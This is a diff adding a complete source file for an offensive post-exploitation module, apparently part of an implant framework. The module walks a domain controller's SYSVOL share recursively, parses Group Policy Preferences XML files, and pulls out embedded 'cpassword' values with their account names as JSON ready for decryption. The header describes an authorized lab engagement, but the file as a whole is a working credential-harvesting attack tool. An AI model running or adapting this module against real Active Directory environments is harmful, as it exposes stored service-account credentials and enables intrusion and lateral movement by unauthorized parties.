@@ -1,0 +1,388 @@
+# gpp_scan.cube — GPP cpassword hunter (Group Policy Preferences, corp.lab)
+#
+# Authorized engagement. Enumerate <<unc>> (default \\DC01\SYSVOL, i.e. the
+# SYSVOL share of the DC of corp.lab - a full default would be
+# \\corp.lab\SYSVOL\corp.lab\Policies; any sub-path works, recursion is
+# automatic) looking for GPP XML files carrying a `cpassword=` attribute
+# (Groups.xml / ScheduledTasks.xml / Services.xml / ...).
+#
+# Usage (runner argv):
+#   cuber gpp_scan.bc [unc [pattern]]
+#   unc        default \\DC01\SYSVOL      (accepts the unc=... form)
+#   pattern    default Groups.xml        (accepts pattern=... ; "*.xml" scans
+#                                         every *.xml, e.g. wine tests)
+#
+# For every *.xml candidate under unc (recursive, up to 1 MiB per file,
+# 4096-byte sequential ReadFile chunks), prints the full UNC path + size,
+# the line(s) containing cpassword= (truncated to 400 chars), the username
+# if visible (userName= / accountName= / userId= closest before the hit),
+# and a parseable line:
+#   SYSTEM ___JSON___ {"file":"\\DC01\SYSVOL\...","user":"svc_backup","cpassword":"....","size":529}
+#
+# Windows-only (kernel32 FFI); under wine it runs unchanged (Z: maps the
+# linux fs). Zero-fork, pure FFI.
+#
+# META name: gpp_scan
+# META desc: hunt GPP cpassword attributes in SYSVOL XML files (Groups.xml etc.)
+# META platform: windows
+# META pack: cred
+# META arg: unc "UNC root to enumerate recursively" default=\\\DC01\SYSVOL
+# META arg: pattern "file name pattern to scan (accepts unc=.../pattern=... too)" default=Groups.xml
+
+lib("kernel32.dll")
+typedef("LPWIN32_FIND_DATAW", "void*")
+
+extern("HANDLE WINAPI FindFirstFileW(LPCWSTR lpFileName, LPWIN32_FIND_DATAW lpFindFileData)")
+extern("BOOL WINAPI FindNextFileW(HANDLE hFindFile, LPWIN32_FIND_DATAW lpFindFileData)")
+extern("BOOL WINAPI FindClose(HANDLE hFindFile)")
+extern("HANDLE WINAPI CreateFileW(LPCWSTR lpFileName, DWORD dwDesiredAccess, DWORD dwShareMode, void* lpSecurityAttributes, DWORD dwCreationDisposition, DWORD dwFlagsAndAttributes, HANDLE hTemplateFile)")
+extern("BOOL WINAPI ReadFile(HANDLE hFile, void* lpBuffer, DWORD nNumberOfBytesToRead, LPDWORD lpNumberOfBytesRead, void* lpOverlapped)")
+extern("BOOL WINAPI CloseHandle(HANDLE hObject)")
+
+# WIN32_FIND_DATAW, pack=0 natural alignment == the real x64 layout (592 B):
+# FILETIME is 2x DWORD (align 4), cFileName sits at offset 44.
+struct("""
+WFD le pack=0:
+  dwFileAttributes u32
+  ftCreationTime u32[2]
+  ftLastAccessTime u32[2]
+  ftLastWriteTime u32[2]
+  nFileSizeHigh u32
+  nFileSizeLow u32
+  dwReserved0 u32
+  dwReserved1 u32
+  cFileName u16[260]
+  cAlternateFileName u16[14]
+""")
+
+MAX_SCAN = 1048576          # 1 MiB cap per file
+MAX_DIRS = 512               # BFS safety cap
+GENERIC_READ = 0x80000000
+FILE_SHARE_RW = 7            # READ|WRITE|DELETE
+OPEN_EXISTING = 3
+FILE_ATTRIBUTE_NORMAL = 0x00000080
+
+g_files = 0                  # xml files opened+read
+g_hits = 0                   # files with at least one cpassword
+g_dirs = 0                    # directories enumerated
+FFDH = 0                     # WFD handle, initialized in main
+gs_queue = ""                # BFS frontier: "<dir>\n<dir>\n..."
+
+
+# ---------------------------------------------------------------------------
+# helpers (globals-only language: every function owns a distinct prefix; no
+# helper keeps state across calls)
+# ---------------------------------------------------------------------------
+
+def ffd_name(h):
+    # decode cFileName (260 utf16 chars) of a WFD struct handle
+    fnv_b = mem.read(WFD.view_cFileName(h), 0, 520)
+    return enc.utf16lez_to_str(fnv_b)
+
+
+def sslice(st, ix, jx):
+    # substring st[ix:jx] via the bytes layer (no str slicing in V1)
+    sl_b = enc.utf8_bytes(st)
+    sl_l = bytes.len(sl_b)
+    sl_a = ix
+    sl_e = jx
+    if sl_a < 0:
+        sl_a = 0
+    if sl_a > sl_l:
+        sl_a = sl_l
+    if sl_e > sl_l:
+        sl_e = sl_l
+    if sl_e < sl_a:
+        sl_e = sl_a
+    return enc.utf8_to_str(bytes.slice(sl_b, sl_a, sl_e - sl_a))
+
+
+def jesc(s):
+    # minimal JSON string escaping: backslash then double quote
+    jr_s = text.replace(s, "\\", "\\\\")
+    jr_s = text.replace(jr_s, "\"", "\\\"")
+    return jr_s
+
+
+def pat_match(name, pat):
+    # one-wildcard fnmatch: "Groups.xml" exact, "*.xml" by extension, "*" all
+    pm_star = text.find(pat, "*")
+    if pm_star == -1:
+        if name == pat:
+            return 1
+        return 0
+    pm_pre = sslice(pat, 0, pm_star)
+    pm_post = sslice(pat, pm_star + 1, len(pat))
+    if text.startswith(name, pm_pre) == 0:
+        return 0
+    if text.endswith(name, pm_post) == 0:
+        return 0
+    return 1
+
+
+def line_start(c, hit):
+    # offset just after the last "\n" strictly before `hit`
+    ls_last = -1
+    ls_from = 0
+    while 1:
+        ls_nl = text.find(c, "\n", ls_from)
+        if ls_nl == -1:
+            break
+        if ls_nl >= hit:
+            break
+        ls_last = ls_nl
+        ls_from = ls_nl + 1
+    if ls_last == -1:
+        return 0
+    return ls_last + 1
+
+
+def line_end(c, hit):
+    ls2_nl = text.find(c, "\n", hit)
+    if ls2_nl == -1:
+        return len(c)
+    return ls2_nl
+
+
+def scan_marker(c, marker, hit):
+    # value of the attribute `marker` at the last occurrence starting before
+    # `hit` ("" when absent). "serName=\"" covers userName=, "ccountName=\""
+    # covers accountName=, "serId=\"" covers *UserId=.
+    sm_pos = -1
+    sm_from = 0
+    while 1:
+        sm_i = text.find(c, marker, sm_from)
+        if sm_i == -1:
+            break
+        if sm_i >= hit:
+            break
+        sm_pos = sm_i
+        sm_from = sm_i + 1
+    if sm_pos == -1:
+        return ""
+    # marker ends with '="', the value starts right after
+    sm_mlen = len(marker)
+    sm_q = sm_pos + sm_mlen       # first char of the value (marker ends with '="')
+    if sm_q >= len(c):
+        return ""
+    sm_end = text.find(c, "\"", sm_q)
+    if sm_end == -1:
+        return ""
+    return sslice(c, sm_q, sm_end)
+
+
+def user_for(c, hit):
+    uw_u = scan_marker(c, "serName=\"", hit)
+    if uw_u == "":
+        uw_u = scan_marker(c, "ccountName=\"", hit)
+    if uw_u == "":
+        uw_u = scan_marker(c, "serId=\"", hit)
+    return uw_u
+
+
+def cpw_value(c, hit):
+    # base64 value of the cpassword attribute whose 'cpassword=' sits at hit
+    cv_q1 = text.find(c, "\"", hit)
+    if cv_q1 == -1:
+        return ""
+    cv_q2 = text.find(c, "\"", cv_q1 + 1)
+    if cv_q2 == -1:
+        return ""
+    return sslice(c, cv_q1 + 1, cv_q2)
+
+
+# ---------------------------------------------------------------------------
+# reporting
+# ---------------------------------------------------------------------------
+
+def report_file(path, fsize, content):
+    # prints hit lines (truncated to 400 chars) + one JSON line per cpassword
+    rf_b = enc.utf8_bytes(content)
+    rf_pos = 0
+    rf_n = 0
+    while 1:
+        rf_hit = text.find(content, "cpassword=", rf_pos)
+        if rf_hit == -1:
+            break
+        rf_val = cpw_value(content, rf_hit)
+        rf_user = user_for(content, rf_hit)
+        rf_st = line_start(content, rf_hit)
+        rf_en = line_end(content, rf_hit)
+        if rf_en - rf_st > 400:
+            rf_en = rf_st + 400
+        rf_line = enc.utf8_to_str(bytes.slice(rf_b, rf_st, rf_en - rf_st))
+        print("  cpassword :", rf_val)
+        print("  user      :", rf_user)
+        print("  line      :", rf_line)
+        print("SYSTEM ___JSON___ {\"file\":\"" + jesc(path) +
+              "\",\"user\":\"" + jesc(rf_user) +
+              "\",\"cpassword\":\"" + rf_val +
+              "\",\"size\":" + str(fsize) + "}")
+        rf_n = rf_n + 1
+        rf_pos = rf_hit + 10          # len("cpassword=")
+        if rf_n >= 16:
+            print("  [!] capped at 16 cpassword per file")
+            break
+    return rf_n
+
+
+# ---------------------------------------------------------------------------
+# file reading (CreateFileW + sequential ReadFile, 4096-byte chunks)
+# ---------------------------------------------------------------------------
+
+def scan_file(path, fsize):
+    print("[xml] " + path + " (" + str(fsize) + " bytes)")
+    g_files = g_files + 1
+    sf_h = CreateFileW(path, GENERIC_READ, FILE_SHARE_RW, 0,
+                       OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, 0)
+    if sf_h == -1:
+        print("  [!] CreateFileW failed (err " + str(ffi.last_err()) + ") for " + path)
+        return 0
+    if sf_h == 0:
+        print("  [!] CreateFileW returned 0 for " + path)
+        return 0
+    sf_buf = mem.new(4096)
+    sf_rd = mem.new(4)
+    sf_data = bytes.new(0)
+    sf_total = 0
+    while 1:
+        sf_want = 4096
+        if sf_total + sf_want > MAX_SCAN:
+            sf_want = MAX_SCAN - sf_total
+        if sf_want <= 0:
+            print("  [!] size cap reached (1 MiB), truncated")
+            break
+        sf_ok = ReadFile(sf_h, mem.ptr(sf_buf), sf_want, mem.ptr(sf_rd), 0)
+        sf_got = mem.get_le(sf_rd, 0, 4)
+        if sf_ok == 0:
+            print("  [!] ReadFile failed")
+            break
+        if sf_got <= 0:
+            break
+        sf_data = bytes.concat(sf_data, mem.read(sf_buf, 0, sf_got))
+        sf_total = sf_total + sf_got
+        if sf_got < sf_want:
+            break
+        if sf_total >= MAX_SCAN:
+            print("  [!] size cap reached (1 MiB), file truncated")
+            break
+    CloseHandle(sf_h)
+    if sf_total == 0:
+        print("  [!] empty or unreadable (" + str(fsize) + " bytes announced)")
+        return 0
+    # decode: UTF-16LE with BOM (GPMC sometimes writes UTF-16), else UTF-8
+    sf_u16 = 0
+    if bytes.len(sf_data) >= 2:
+        sf_b0 = bytes.get_le(sf_data, 0, 1)
+        sf_b1 = bytes.get_le(sf_data, 1, 1)
+        if sf_b0 == 255:
+            if sf_b1 == 254:
+                sf_u16 = 1
+    sf_content = sf_data
+    if sf_u16 == 1:
+        sf_content = enc.utf16lez_to_str(sf_data, 2)
+    else:
+        sf_content = enc.utf8_to_str(sf_data)
+    sf_n = report_file(path, fsize, sf_content)
+    if sf_n > 0:
+        g_hits = g_hits + 1
+    return sf_n
+
+
+# ---------------------------------------------------------------------------
+# directory enumeration (BFS; no recursion -> globals stay interference-free)
+# ---------------------------------------------------------------------------
+
+def process_dir(dpath, ffdh, pattern):
+    pd_ptr = mem.ptr(ffdh)
+    # pass 1: subdirectories via "\*"
+    pd_h = FindFirstFileW(dpath + "\\*", pd_ptr)
+    if pd_h != -1:
+        while 1:
+            pd_a = WFD.dwFileAttributes(ffdh)
+            pd_bit = (pd_a / 16) - ((pd_a / 32) * 2)   # isolates 0x10 (int div)
+            pd_n = ffd_name(ffdh)
+            if pd_bit == 1:
+                if pd_n != ".":
+                    if pd_n != "..":
+                        gs_queue = gs_queue + dpath + "\\" + pd_n + "\n"
+            pd_ok = FindNextFileW(pd_h, pd_ptr)
+            if pd_ok == 0:
+                break
+        FindClose(pd_h)
+    else:
+        print("  [!] FindFirstFileW failed on " + dpath + " -> gle " + str(ffi.last_err()))
+    # pass 2: *.xml candidates, filtered by `pattern`
+    pd_h2 = FindFirstFileW(dpath + "\\*.xml", pd_ptr)
+    if pd_h2 != -1:
+        while 1:
+            pd_n2 = ffd_name(ffdh)
+            if pat_match(pd_n2, pattern) == 1:
+                pd_fsize = WFD.nFileSizeHigh(ffdh) * 4294967296
+                pd_fsize = pd_fsize + WFD.nFileSizeLow(ffdh)
+                scan_file(dpath + "\\" + pd_n2, pd_fsize)
+            pd_ok2 = FindNextFileW(pd_h2, pd_ptr)
+            if pd_ok2 == 0:
+                break
+        FindClose(pd_h2)
+    return 0
+
+
+# ---------------------------------------------------------------------------
+# main
+# ---------------------------------------------------------------------------
+
+def main():
+    config.set("POLY", "FFI ", 1)
+    print("gpp_scan - GPP cpassword hunter (authorized engagement corp.lab)")
+
+    gs_unc = "\\\\DC01\\SYSVOL"
+    gs_pat = "Groups.xml"
+    gs_n = args.count()
+    if gs_n >= 1:
+        gs_unc = args.get(0)
+    if gs_n >= 2:
+        gs_pat = args.get(1)
+    # arg0 alone can be the pattern (unc stays default) - avoids UNC quoting hell
+    if text.startswith(gs_unc, "pattern=") == 1:
+        gs_pat = sslice(gs_unc, 8, len(gs_unc))
+        gs_unc = "\\\\DC01\\SYSVOL"
+    if text.startswith(gs_unc, "unc=") == 1:
+        gs_unc = sslice(gs_unc, 4, len(gs_unc))
+    if text.startswith(gs_pat, "pattern=") == 1:
+        gs_pat = sslice(gs_pat, 8, len(gs_pat))
+    if text.startswith(gs_pat, "pat=") == 1:
+        gs_pat = sslice(gs_pat, 4, len(gs_pat))
+    # normalize //server/share -> \\server\\share : forward slashes survive
+    # every argv/shell quoting layer, backslashes rarely do
+    gs_unc = text.replace(gs_unc, "/", "\\")
+    print("root   :", gs_unc)
+    print("pattern:", gs_pat)
+
+    if sys.platform() != "windows":
+        print("[!] this module is Windows-shaped (FindFirstFileW/CreateFileW/ReadFile);")
+        print("    run it on the Windows implant or under wine (files: *.xml under root)")
+        return 0
+
+    FFDH = WFD.new()
+    gs_queue = gs_unc + "\n"
+    while gs_queue != "":
+        gs_i = text.find(gs_queue, "\n")
+        gs_cur = ""
+        gs_rest = ""
+        if gs_i == -1:
+            gs_cur = gs_queue
+            gs_queue = ""
+        else:
+            gs_cur = sslice(gs_queue, 0, gs_i)
+            gs_queue = sslice(gs_queue, gs_i + 1, len(gs_queue))
+        g_dirs = g_dirs + 1
+        print("[dir] " + gs_cur)
+        process_dir(gs_cur, FFDH, gs_pat)
+        if g_dirs >= MAX_DIRS:
+            print("[!] directory cap reached (" + str(MAX_DIRS) + "), stopping")
+            gs_queue = ""
+
+    print("done: " + str(g_dirs) + " dirs, " + str(g_files) +
+          " xml files read, " + str(g_hits) + " with cpassword")
+    return 0
